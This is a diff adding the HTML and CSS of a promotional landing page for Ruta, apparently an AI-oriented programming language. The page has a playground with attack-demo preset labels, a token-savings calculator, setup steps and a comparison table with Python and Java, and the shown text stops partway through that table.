@@ -1,0 +1,1641 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Ruta — AI-Native Programming Language | Cut AI Coding Costs by 10×</title>
+  <meta name="description" content="Open-source AI-native programming language for vibe-coders and engineering teams. Python clarity, TypeScript types, Go strictness, OWASP compile-time security, 10x lower LLM costs." />
+  <style>
+    :root {
+      --bg: #0c0517;
+      --surface: #170b2b;
+      --surface-2: #22113e;
+      --border: #3d216e;
+      --text: #faf7ff;
+      --muted: #c1b2dc;
+      --purple: #a855f7;
+      --purple-bright: #c084fc;
+      --purple-deep: #7e22ce;
+      --yellow: #facc15;
+      --yellow-bright: #fde047;
+      --green: #34d399;
+      --red: #fb7185;
+      --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      --sans: -apple-system, BlinkMacSystemFont, "Inter", "Segoe UI", Roboto, sans-serif;
+    }
+
+    * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
+    body {
+      margin: 0;
+      font-family: var(--sans);
+      background:
+        radial-gradient(circle at 82% 4%, rgba(250, 204, 21, 0.16), transparent 34%),
+        radial-gradient(circle at 14% 18%, rgba(168, 85, 247, 0.28), transparent 42%),
+        radial-gradient(circle at 50% 85%, rgba(126, 34, 206, 0.2), transparent 45%),
+        var(--bg);
+      color: var(--text);
+      line-height: 1.55;
+    }
+
+    a { color: var(--yellow); text-decoration: none; }
+    a:hover { text-decoration: underline; }
+
+    .container {
+      max-width: 1240px;
+      margin: 0 auto;
+      padding: 18px 20px 80px;
+    }
+
+    /* Top Nav */
+    nav {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 14px;
+      padding: 10px 0 20px;
+      border-bottom: 1px solid var(--border);
+      margin-bottom: 34px;
+    }
+    .logo {
+      font-size: 1.45rem;
+      font-weight: 900;
+      letter-spacing: -0.02em;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .logo-dot {
+      width: 12px;
+      height: 12px;
+      border-radius: 50%;
+      background: var(--yellow);
+      box-shadow: 0 0 14px var(--yellow);
+    }
+    .badge {
+      font-size: 0.72rem;
+      font-weight: 800;
+      padding: 3px 9px;
+      border-radius: 999px;
+      background: rgba(250, 204, 21, 0.16);
+      color: var(--yellow);
+      border: 1px solid rgba(250, 204, 21, 0.45);
+    }
+    .nav-right {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 18px;
+    }
+    .nav-links {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 18px;
+      font-size: 0.9rem;
+      font-weight: 600;
+    }
+    .nav-links a { color: var(--muted); }
+    .nav-links a:hover { color: var(--yellow); text-decoration: none; }
+
+    .lang-switch {
+      display: inline-flex;
+      background: var(--surface-2);
+      border: 1px solid var(--border);
+      border-radius: 999px;
+      padding: 3px;
+      gap: 2px;
+    }
+    .lang-btn {
+      background: transparent;
+      border: none;
+      color: var(--muted);
+      font-weight: 800;
+      font-size: 0.78rem;
+      padding: 5px 11px;
+      border-radius: 999px;
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+    .lang-btn.active {
+      background: var(--yellow);
+      color: #160926;
+    }
+
+    /* Hero */
+    .hero {
+      text-align: center;
+      max-width: 900px;
+      margin: 0 auto 32px;
+    }
+    .hero-eyebrow {
+      display: inline-block;
+      font-size: 0.8rem;
+      font-weight: 800;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      color: var(--yellow);
+      background: rgba(168, 85, 247, 0.22);
+      border: 1px solid rgba(168, 85, 247, 0.55);
+      padding: 5px 14px;
+      border-radius: 999px;
+      margin-bottom: 16px;
+    }
+    .hero h1 {
+      font-size: clamp(2.1rem, 4.8vw, 3.35rem);
+      line-height: 1.08;
+      letter-spacing: -0.03em;
+      margin: 0 0 16px;
+    }
+    .hero h1 span {
+      background: linear-gradient(90deg, var(--yellow), var(--purple-bright));
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+    .hero p {
+      font-size: 1.08rem;
+      color: var(--muted);
+      margin: 0 auto 26px;
+      max-width: 740px;
+    }
+    .hero-actions {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 12px;
+    }
+    .proof-strip {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 10px;
+      margin-top: 22px;
+    }
+    .proof-pill {
+      font-size: 0.8rem;
+      font-weight: 700;
+      color: var(--text);
+      background: rgba(23, 11, 43, 0.85);
+      border: 1px solid var(--border);
+      padding: 6px 13px;
+      border-radius: 999px;
+    }
+    .proof-pill strong { color: var(--yellow); }
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      padding: 12px 22px;
+      border-radius: 10px;
+      font-weight: 800;
+      font-size: 0.94rem;
+      cursor: pointer;
+      border: 1px solid var(--border);
+      transition: all 0.15s ease;
+    }
+    .btn-primary {
+      background: linear-gradient(135deg, var(--yellow), #eab308);
+      color: #160926;
+      border: none;
+      box-shadow: 0 6px 24px rgba(250, 204, 21, 0.28);
+    }
+    .btn-primary:hover { transform: translateY(-1px); filter: brightness(1.06); text-decoration: none; }
+    .btn-purple {
+      background: linear-gradient(135deg, var(--purple), var(--purple-deep));
+      color: #fff;
+      border: none;
+      box-shadow: 0 6px 24px rgba(168, 85, 247, 0.3);
+    }
+    .btn-purple:hover { transform: translateY(-1px); filter: brightness(1.08); text-decoration: none; }
+    .btn-secondary {
+      background: var(--surface);
+      color: var(--text);
+    }
+    .btn-secondary:hover { border-color: var(--yellow); color: var(--yellow); text-decoration: none; }
+
+    /* 6 USPs Grid */
+    .usp-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 14px;
+      margin: 0 0 42px;
+    }
+    @media (max-width: 960px) { .usp-grid { grid-template-columns: repeat(2, 1fr); } }
+    @media (max-width: 620px) { .usp-grid { grid-template-columns: 1fr; } }
+    .usp-card {
+      background: linear-gradient(160deg, var(--surface), var(--surface-2));
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 18px 20px;
+      transition: border-color 0.15s ease, transform 0.15s ease;
+    }
+    .usp-card:hover {
+      border-color: var(--yellow);
+      transform: translateY(-2px);
+    }
+    .usp-num {
+      display: inline-block;
+      font-size: 0.72rem;
+      font-weight: 900;
+      color: #160926;
+      background: var(--yellow);
+      padding: 2px 8px;
+      border-radius: 6px;
+      margin-bottom: 10px;
+    }
+    .usp-card h3 {
+      margin: 0 0 6px;
+      font-size: 1.02rem;
+      color: var(--text);
+    }
+    .usp-card p {
+      margin: 0;
+      font-size: 0.87rem;
+      color: var(--muted);
+    }
+
+    /* Section Head */
+    .section-head {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      margin: 44px 0 16px;
+    }
+    .section-head h2 { margin: 0; font-size: 1.55rem; letter-spacing: -0.02em; }
+    .section-head .sub { color: var(--muted); font-size: 0.92rem; }
+
+    /* Playground */
+    .presets {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+    .preset-btn {
+      background: var(--surface);
+      color: var(--text);
+      border: 1px solid var(--border);
+      padding: 8px 14px;
+      border-radius: 8px;
+      cursor: pointer;
+      font-size: 0.84rem;
+      font-weight: 600;
+      transition: all 0.15s ease;
+    }
+    .preset-btn:hover { border-color: var(--yellow); color: var(--yellow); }
+    .preset-btn.active {
+      background: rgba(250, 204, 21, 0.16);
+      border-color: var(--yellow);
+      color: var(--yellow);
+    }
+    .preset-btn.danger-preset { border-color: rgba(251, 113, 133, 0.4); }
+    .preset-btn.danger-preset:hover, .preset-btn.danger-preset.active {
+      border-color: var(--red);
+      color: var(--red);
+      background: rgba(251, 113, 133, 0.14);
+    }
+
+    .grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 16px;
+      margin-bottom: 24px;
+    }
+    @media (max-width: 900px) { .grid { grid-template-columns: 1fr; } }
+
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+    }
+    .panel-header {
+      background: var(--surface-2);
+      padding: 10px 14px;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 0.85rem;
+      font-weight: 700;
+      gap: 8px;
+    }
+    .tabs { display: flex; gap: 6px; flex-wrap: wrap; }
+    .tab {
+      background: transparent;
+      border: 1px solid transparent;
+      color: var(--muted);
+      padding: 4px 10px;
+      border-radius: 6px;
+      cursor: pointer;
+      font-size: 0.8rem;
+      font-weight: 700;
+    }
+    .tab.active {
+      background: var(--purple-deep);
+      border-color: var(--purple);
+      color: #fff;
+    }
+
+    textarea#editor {
+      width: 100%;
+      min-height: 360px;
+      background: transparent;
+      color: #faf5ff;
+      border: none;
+      padding: 16px;
+      font-family: var(--mono);
+      font-size: 0.88rem;
+      line-height: 1.55;
+      resize: vertical;
+      outline: none;
+      tab-size: 2;
+    }
+
+    pre#output {
+      margin: 0;
+      padding: 16px;
+      min-height: 360px;
+      max-height: 500px;
+      overflow: auto;
+      font-family: var(--mono);
+      font-size: 0.84rem;
+      line-height: 1.55;
+      white-space: pre-wrap;
+      word-break: break-word;
+    }
+
+    .status-pill {
+      font-size: 0.78rem;
+      font-weight: 800;
+      padding: 5px 12px;
+      border-radius: 999px;
+    }
+    .status-ok { background: rgba(52, 211, 153, 0.16); color: var(--green); border: 1px solid rgba(52, 211, 153, 0.45); }
+    .status-err { background: rgba(251, 113, 133, 0.16); color: var(--red); border: 1px solid rgba(251, 113, 133, 0.45); }
+
+    .diag-list { padding: 14px; display: flex; flex-direction: column; gap: 10px; }
+    .diag-item {
+      background: rgba(251, 113, 133, 0.1);
+      border: 1px solid rgba(251, 113, 133, 0.4);
+      border-radius: 8px;
+      padding: 12px;
+      font-size: 0.86rem;
+    }
+    .diag-code { color: var(--red); font-family: var(--mono); font-weight: 800; }
+    .diag-fix { color: var(--yellow); font-family: var(--mono); margin-top: 6px; font-size: 0.82rem; }
+
+    /* Calculator + Sandbox Benchmark */
+    .calc-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 24px;
+      margin-bottom: 36px;
+    }
+    .controls {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+      gap: 16px;
+      margin-bottom: 22px;
+      padding: 16px;
+      background: var(--surface-2);
+      border-radius: 12px;
+      border: 1px solid var(--border);
+    }
+    .control label {
+      display: flex;
+      justify-content: space-between;
+      font-size: 0.84rem;
+      color: var(--muted);
+      margin-bottom: 8px;
+    }
+    .control label strong { color: var(--yellow); }
+    select {
+      width: 100%;
+      background: var(--bg);
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 10px;
+      font-size: 0.86rem;
+      font-weight: 600;
+    }
+    input[type="range"] { width: 100%; accent-color: var(--yellow); }
+    .toggle-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-size: 0.86rem;
+      cursor: pointer;
+    }
+    .toggle-row input { width: 18px; height: 18px; accent-color: var(--yellow); }
+
+    .kpi-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 14px;
+      margin-bottom: 22px;
+    }
+    .kpi {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 16px;
+    }
+    .kpi .label { font-size: 0.74rem; color: var(--muted); text-transform: uppercase; letter-spacing: 0.05em; font-weight: 700; }
+    .kpi .value { font-size: 1.75rem; font-weight: 900; margin-top: 6px; }
+    .kpi .sub { font-size: 0.8rem; color: var(--muted); margin-top: 4px; }
+    .kpi.highlight {
+      border-color: var(--yellow);
+      background: linear-gradient(135deg, rgba(250, 204, 21, 0.16), rgba(168, 85, 247, 0.16));
+    }
+    .kpi.highlight .value { color: var(--yellow); }
+
+    .bench-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.85rem;
+      background: var(--bg);
+      border-radius: 10px;
+      overflow: hidden;
+      border: 1px solid var(--border);
+    }
+    .bench-table th, .bench-table td {
+      padding: 10px 12px;
+      text-align: left;
+      border-bottom: 1px solid var(--border);
+    }
+    .bench-table th {
+      background: var(--surface-2);
+      color: var(--yellow);
+      font-weight: 700;
+      font-size: 0.78rem;
+      text-transform: uppercase;
+    }
+
+    /* 3 Simple Steps */
+    .steps-grid {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 16px;
+      margin-bottom: 28px;
+    }
+    @media (max-width: 860px) { .steps-grid { grid-template-columns: 1fr; } }
+    .step-card {
+      background: linear-gradient(160deg, var(--surface), var(--surface-2));
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 22px;
+      position: relative;
+    }
+    .step-card:hover { border-color: var(--yellow); }
+    .step-badge {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 34px;
+      height: 34px;
+      border-radius: 10px;
+      background: var(--yellow);
+      color: #160926;
+      font-weight: 900;
+      font-size: 1rem;
+      margin-bottom: 12px;
+    }
+    .step-card h3 { margin: 0 0 8px; font-size: 1.08rem; color: var(--text); }
+    .step-card p { margin: 0 0 12px; font-size: 0.88rem; color: var(--muted); }
+    .step-card pre {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 10px 12px;
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      overflow-x: auto;
+      white-space: pre-wrap;
+      margin: 0;
+    }
+
+    /* Quickstart & Docs */
+    .docs-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(320px, 1fr));
+      gap: 16px;
+      margin-bottom: 40px;
+    }
+    .doc-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 20px;
+    }
+    .doc-card h3 { margin: 0 0 10px; font-size: 1.05rem; color: var(--yellow); }
+    .doc-card pre {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 12px;
+      font-family: var(--mono);
+      font-size: 0.8rem;
+      overflow-x: auto;
+      margin: 10px 0 0;
+    }
+
+    /* Roadmap */
+    .roadmap-grid {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 14px;
+      margin-bottom: 42px;
+    }
+    @media (max-width: 980px) { .roadmap-grid { grid-template-columns: repeat(2, 1fr); } }
+    @media (max-width: 600px) { .roadmap-grid { grid-template-columns: 1fr; } }
+    .rm-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 18px;
+    }
+    .rm-card.live {
+      border-color: var(--yellow);
+      background: linear-gradient(160deg, rgba(250, 204, 21, 0.12), var(--surface-2));
+    }
+    .rm-tag {
+      display: inline-block;
+      font-size: 0.72rem;
+      font-weight: 900;
+      padding: 3px 9px;
+      border-radius: 999px;
+      margin-bottom: 10px;
+      background: rgba(168, 85, 247, 0.22);
+      color: var(--purple-bright);
+      border: 1px solid rgba(168, 85, 247, 0.45);
+    }
+    .rm-card.live .rm-tag {
+      background: var(--yellow);
+      color: #160926;
+      border-color: var(--yellow);
+    }
+    .rm-card h3 { margin: 0 0 8px; font-size: 1.02rem; }
+    .rm-card ul { margin: 0; padding-left: 16px; color: var(--muted); font-size: 0.84rem; }
+    .rm-card li { margin-bottom: 5px; }
+
+    /* Support / Donate */
+    .donate-card {
+      background: linear-gradient(135deg, rgba(168, 85, 247, 0.2), rgba(250, 204, 21, 0.12));
+      border: 2px solid var(--purple);
+      border-radius: 18px;
+      padding: 28px;
+      display: grid;
+      grid-template-columns: 1.15fr 1fr;
+      gap: 24px;
+      align-items: center;
+    }
+    @media (max-width: 860px) { .donate-card { grid-template-columns: 1fr; } }
+    .donate-card h2 { margin: 0 0 10px; font-size: 1.6rem; }
+    .donate-card p { margin: 0 0 16px; color: var(--muted); font-size: 0.94rem; }
+    .tier-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+    .tier-btn {
+      background: var(--surface);
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 14px;
+      font-weight: 800;
+      cursor: pointer;
+    }
+    .tier-btn.active {
+      background: var(--yellow);
+      color: #160926;
+      border-color: var(--yellow);
+    }
+    .donate-input-row {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 14px;
+    }
+    .donate-input-row input {
+      flex: 1;
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 10px 12px;
+      color: var(--text);
+      font-size: 0.95rem;
+      font-weight: 700;
+    }
+    .wallet-box {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 12px 14px;
+      font-family: var(--mono);
+      font-size: 0.8rem;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 10px;
+      margin-top: 10px;
+    }
+    .copy-btn {
+      background: var(--purple-deep);
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      padding: 6px 10px;
+      font-weight: 700;
+      font-size: 0.76rem;
+      cursor: pointer;
+    }
+    .copy-btn:hover { background: var(--purple); }
+
+    footer {
+      margin-top: 56px;
+      padding-top: 20px;
+      border-top: 1px solid var(--border);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      gap: 12px;
+      color: var(--muted);
+      font-size: 0.85rem;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <nav>
+      <div class="logo">
+        <span class="logo-dot"></span>
+        Ruta <span class="badge">v0.2 · MIT</span>
+      </div>
+      <div class="nav-right">
+        <div class="nav-links">
+          <a href="#playground" data-i18n="nav_compiler">Compiler</a>
+          <a href="#calculator" data-i18n="nav_calc">Benchmarks &amp; 10×</a>
+          <a href="#quickstart" data-i18n="nav_start">3 Steps</a>
+          <a href="#roadmap" data-i18n="nav_roadmap">Roadmap</a>
+          <a href="https://github.com/vadim-ai/ruta-lang" target="_blank" rel="noopener">GitHub</a>
+          <a href="#donate" data-i18n="nav_donate">Donate</a>
+        </div>
+        <div class="lang-switch" aria-label="Language switcher">
+          <button class="lang-btn active" data-lang="en">EN</button>
+          <button class="lang-btn" data-lang="ru">RU</button>
+        </div>
+      </div>
+    </nav>
+
+    <!-- HERO -->
+    <section class="hero">
+      <div class="hero-eyebrow" data-i18n="hero_eyebrow">Open-Source · AI-Native Backend Language for Vibe-Coders &amp; Teams</div>
+      <h1 data-i18n="hero_title">The First <span>AI-Native Backend Language</span> — 10× Cheaper LLM Code, Zero OWASP Holes</h1>
+      <p data-i18n="hero_sub">
+        Ruta blends Python readability, TypeScript types, and Go strictness. It compiles directly to clean TypeScript, blocks SQLi / XSS / SSRF at compile time, and starts in 2 minutes.
+      </p>
+      <div class="hero-actions">
+        <a href="#playground" class="btn btn-primary" data-i18n="cta_compiler">Try Live Compiler</a>
+        <a href="https://github.com/vadim-ai/ruta-lang" target="_blank" rel="noopener" class="btn btn-purple">GitHub ★</a>
+        <a href="#calculator" class="btn btn-secondary" data-i18n="cta_calc">Calculate 10× Savings</a>
+        <a href="#donate" class="btn btn-secondary" data-i18n="cta_donate">Donate</a>
+      </div>
+      <div class="proof-strip">
+        <span class="proof-pill"><strong>-60%</strong> <span data-i18n="pf_1">tokens vs TypeScript</span></span>
+        <span class="proof-pill"><strong>0</strong> <span data-i18n="pf_2">SQLi / XSS / SSRF</span></span>
+        <span class="proof-pill"><strong>100%</strong> <span data-i18n="pf_3">Eject to TypeScript</span></span>
+        <span class="proof-pill"><strong>2 min</strong> <span data-i18n="pf_4">Zero-dep Setup</span></span>
+      </div>
+    </section>
+
+    <!-- 6 USPs -->
+    <section class="usp-grid">
+      <div class="usp-card">
+        <span class="usp-num">01 · COST</span>
+        <h3 data-i18n="usp1_t">10× Lower AI Agent Bills</h3>
+        <p data-i18n="usp1_d">Measured in our sandbox: -60% fewer tokens, 1.5 iterations instead of 4+, plus safe Model Downscaling to fast LLMs.</p>
+      </div>
+      <div class="usp-card">
+        <span class="usp-num">02 · SECURITY</span>
+        <h3 data-i18n="usp2_t">Zero PHP-Class Vulnerabilities</h3>
+        <p data-i18n="usp2_d">Untrusted&lt;T&gt; taint-tracking &amp; capability guards block SQLi, XSS, SSRF, Path Traversal, and secret leaks before runtime.</p>
+      </div>
+      <div class="usp-card">
+        <span class="usp-num">03 · VIBE-CODING</span>
+        <h3 data-i18n="usp3_t">Python Syntax LLMs Already Know</h3>
+        <p data-i18n="usp3_d">No alien syntax. 62% fewer lines of code, built-in route / match / test, zero boilerplate, instant comprehension.</p>
+      </div>
+      <div class="usp-card">
+        <span class="usp-num">04 · SELF-HEALING</span>
+        <h3 data-i18n="usp4_t">Agent-Ready JSON Diagnostics</h3>
+        <p data-i18n="usp4_d">Compiler outputs structured JSON with exact 'fix' instructions so Cursor, Claude Code &amp; Codex fix bugs in 1 step.</p>
+      </div>
+      <div class="usp-card">
+        <span class="usp-num">05 · SPEED</span>
+        <h3 data-i18n="usp5_t">2-Minute Setup, Zero Dependencies</h3>
+        <p data-i18n="usp5_d">One command (`ruta init`) creates your API + `.cursorrules` + built-in MCP server. No heavy toolchains.</p>
+      </div>
+      <div class="usp-card">
+        <span class="usp-num">06 · NO LOCK-IN</span>
+        <h3 data-i18n="usp6_t">Eject to Clean TypeScript Anytime</h3>
+        <p data-i18n="usp6_d">Compiles to readable, strict TypeScript for Node, Bun, Edge, or Browser. Enterprise teams keep 100% ownership.</p>
+      </div>
+    </section>
+
+    <!-- LIVE COMPILER -->
+    <div id="playground" class="section-head">
+      <div>
+        <h2 data-i18n="pg_title">Live Browser Compiler (Ruta v0.2)</h2>
+        <div class="sub" data-i18n="pg_sub">Runs 100% locally in your browser · Test real OWASP attack blocks or write your own code</div>
+      </div>
+      <div id="statusPill" class="status-pill status-ok">✔ Compiled safely</div>
+    </div>
+
+    <div class="presets">
+      <button class="preset-btn active" data-preset="safe_api" data-i18n="pre_api">✔ Safe API + Route + Match</button>
+      <button class="preset-btn danger-preset" data-preset="sqli" data-i18n="pre_sqli">✖ Attack: SQL Injection</button>
+      <button class="preset-btn danger-preset" data-preset="owasp" data-i18n="pre_owasp">✖ Attack: XSS + SSRF + Path</button>
+      <button class="preset-btn danger-preset" data-preset="cap_leak" data-i18n="pre_leak">✖ Attack: Secret Leak</button>
+      <button class="preset-btn" data-preset="webhook" data-i18n="pre_hook">✔ Stripe Webhook</button>
+    </div>
+
+    <div class="grid">
+      <div class="panel">
+        <div class="panel-header">
+          <span data-i18n="panel_src">Ruta Source (.ruta)</span>
+          <span id="elTokenBadge" style="color: var(--yellow); font-family: var(--mono);">0 tokens</span>
+        </div>
+        <textarea id="editor" spellcheck="false"></textarea>
+      </div>
+
+      <div class="panel">
+        <div class="panel-header">
+          <div class="tabs">
+            <button class="tab active" data-tab="ts">TypeScript</button>
+            <button class="tab" data-tab="json">Agent JSON</button>
+            <button class="tab" data-tab="audit">Security Audit</button>
+          </div>
+          <span id="tsTokenBadge" style="color: var(--muted); font-family: var(--mono);">0 TS tokens</span>
+        </div>
+        <div id="outputContainer">
+          <pre id="output"></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- CALCULATOR POWERED BY SANDBOX BENCHMARK -->
+    <div id="calculator" class="section-head">
+      <div>
+        <h2 data-i18n="calc_title">10× Savings Calculator (Real Sandbox Benchmark Data)</h2>
+        <div class="sub" data-i18n="calc_sub">Backed by real token measurements from our project sandbox: Ruta vs production TypeScript + Zod</div>
+      </div>
+    </div>
+
+    <section class="calc-card">
+      <div class="controls">
+        <div class="control">
+          <label><span data-i18n="ctrl_source">Benchmark dataset</span></label>
+          <select id="benchSelect">
+            <option value="avg">Sandbox Average (3 Real Tasks · -60% tokens)</option>
+            <option value="user_api">Sandbox: User Auth &amp; DB API (-63% tokens)</option>
+            <option value="stripe_webhook">Sandbox: Stripe Payment Webhook (-61% tokens)</option>
+            <option value="rbac_notify">Sandbox: RBAC + Batch Notify (-55% tokens)</option>
+            <option value="live">Live Playground Editor Code</option>
+          </select>
+        </div>
+        <div class="control">
+          <label><span data-i18n="ctrl_tasks">AI agent tasks / month</span> <strong id="tasksVal">1,000</strong></label>
+          <input id="tasksSlider" type="range" min="100" max="10000" step="100" value="1000" />
+        </div>
+        <div class="control">
+          <label><span data-i18n="ctrl_price">Flagship LLM ($ per 1M in/out)</span> <strong id="flagshipVal">$5 / $15</strong></label>
+          <input id="priceSlider" type="range" min="2" max="15" step="1" value="5" />
+        </div>
+        <div class="control" style="display:flex; align-items:center;">
+          <label class="toggle-row" style="margin:0; color:var(--text);">
+            <input id="downscaleToggle" type="checkbox" checked />
+            <span data-i18n="ctrl_downscale"><strong>Model Downscaling</strong> (fast LLM + Ruta compiler guard)</span>
+          </label>
+        </div>
+      </div>
+
+      <div class="kpi-grid">
+        <div class="kpi">
+          <div class="label" data-i18n="kpi_comp">Measured Token Compression</div>
+          <div class="value" id="kpiCompression">-60%</div>
+          <div class="sub" id="kpiTokensSub">167 Ruta vs 415 TS tokens</div>
+        </div>
+        <div class="kpi">
+          <div class="label" data-i18n="kpi_trad">Traditional Stack (TS/Py/Go)</div>
+          <div class="value" id="kpiTradCost">$0</div>
+          <div class="sub" data-i18n="kpi_trad_sub">per month (~4 iterations, flagship LLM)</div>
+        </div>
+        <div class="kpi">
+          <div class="label" data-i18n="kpi_el">With Ruta</div>
+          <div class="value" id="kpiElCost" style="color: var(--purple-bright);">$0</div>
+          <div class="sub" data-i18n="kpi_el_sub">per month (~1.5 iterations + JSON fix)</div>
+        </div>
+        <div class="kpi highlight">
+          <div class="label" data-i18n="kpi_mult">Total Cost Reduction</div>
+          <div class="value" id="kpiFactor">×10+</div>
+          <div class="sub" id="kpiSavedSub">Saves $0 / mo</div>
+        </div>
+      </div>
+
+      <div style="overflow-x:auto;">
+        <table class="bench-table">
+          <thead>
+            <tr>
+              <th data-i18n="th_task">Sandbox Task</th>
+              <th data-i18n="th_lines">Lines (Ruta vs TS)</th>
+              <th data-i18n="th_tokens">Tokens (Ruta vs TS)</th>
+              <th data-i18n="th_red">Token Reduction</th>
+              <th data-i18n="th_sec">Compile-Time Security</th>
+            </tr>
+          </thead>
+          <tbody id="benchBody"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- 3 SIMPLE STEPS -->
+    <div id="quickstart" class="section-head">
+      <div>
+        <h2 data-i18n="qs_title">How to Start in 3 Simple Steps</h2>
+        <div class="sub" data-i18n="qs_sub">Zero dependencies · Works with Cursor, Claude Code, Antigravity, Codex &amp; any LLM</div>
+      </div>
+    </div>
+
+    <section class="steps-grid">
+      <div class="step-card">
+        <div class="step-badge">1</div>
+        <h3 data-i18n="step1_t">Download the Library</h3>
+        <p data-i18n="step1_d">Install via CLI or clone from GitHub — zero external dependencies, only Node.js 20+.</p>
+        <pre>npx ruta-lang init my-app
+cd my-app</pre>
+      </div>
+      <div class="step-card">
+        <div class="step-badge">2</div>
+        <h3 data-i18n="step2_t">Use the Prompt or MCP</h3>
+        <p data-i18n="step2_d">Paste this 1-line prompt into your AI agent (or connect MCP) so it writes &amp; verifies Ruta automatically:</p>
+        <pre id="agentPromptBox">Write backend handlers in Ruta (.ruta), run `ruta check --json`, apply any `fix`, and compile to TypeScript.</pre>
+        <button class="copy-btn" id="copyPromptBtn" style="margin-top:10px;" data-i18n="step2_copy">Copy Prompt</button>
+      </div>
+      <div class="step-card">
+        <div class="step-badge">3</div>
+        <h3 data-i18n="step3_t">Save 10× on Every Generation</h3>
+        <p data-i18n="step3_d">Cut tokens by 60%, drop retries from 4+ to 1.5, block OWASP bugs at compile time, and ship clean TypeScript.</p>
+        <pre>✔ 60% fewer tokens
+✔ 0 SQLi / XSS / SSRF bugs
+✔ Clean TypeScript output</pre>
+      </div>
+    </section>
+
+    <!-- COMPARISON: RUTA VS PYTHON VS JAVA -->
+    <div class="section-head" style="margin-top:28px;">
+      <div>
+        <h2 data-i18n="cmp_title">Ruta vs Python vs Java (for AI Agents)</h2>
+        <div class="sub" data-i18n="cmp_sub">Why human-era languages burn your AI budget — and how Ruta fixes it</div>
+      </div>
+    </div>
+
+    <div style="overflow-x:auto; margin-bottom: 36px;">
+      <table class="bench-table">
+        <thead>
+          <tr>
+            <th data-i18n="cmp_h1">Criterion</th>
+            <th style="color: var(--yellow);">Ruta (AI-Native)</th>
+            <th>Python</th>
+            <th>Java</th>
+          </tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td><strong data-i18n="cmp_r1">Tokens per API endpoint</strong></td>
+            <td style="color: var(--green); font-weight: 800;">~145 tokens (1×)</td>
+            <td>~260 tokens (1.8×)</td>
+            <td>~650+ tokens (4.5×)</td>
+          </tr>
+          <tr>
+            <td><strong data-i18n="cmp_r2">Static Type Safety</strong></td>
+            <td style="color: var(--green); font-weight: 800;" data-i18n="cmp_r2_ruta">Strict (no any, no null)</td>
+            <td data-i18n="cmp_r2_py">Dynamic (runtime crashes)</td>
+            <td data-i18n="cmp_r2_java">Static (NullPointerException)</td>
+          </tr>
+          <tr>
+            <td><strong data-i18n="cmp_r3">SQLi / XSS / SSRF Protection</strong></td>
+            <td style="color: var(--green); font-weight: 800;" data-i18n="cmp_r3_ruta">Built into compiler (Untrusted&lt;T&gt;)</td>
+            <td data-i18n="cmp_r3_py">Manual / external linters</td>
+            <td data-i18n="cmp_r3_java">Manual / heavy frameworks</td>
+          </tr>
+          <tr>
+            <td><strong data-i18n="cmp_r4">Prompt Injection Isolation</strong></td>
+            <td style="color: var(--green); font-weight: 800;" data-i18n="cmp_r4_ruta">Capability guards (uses)</td>
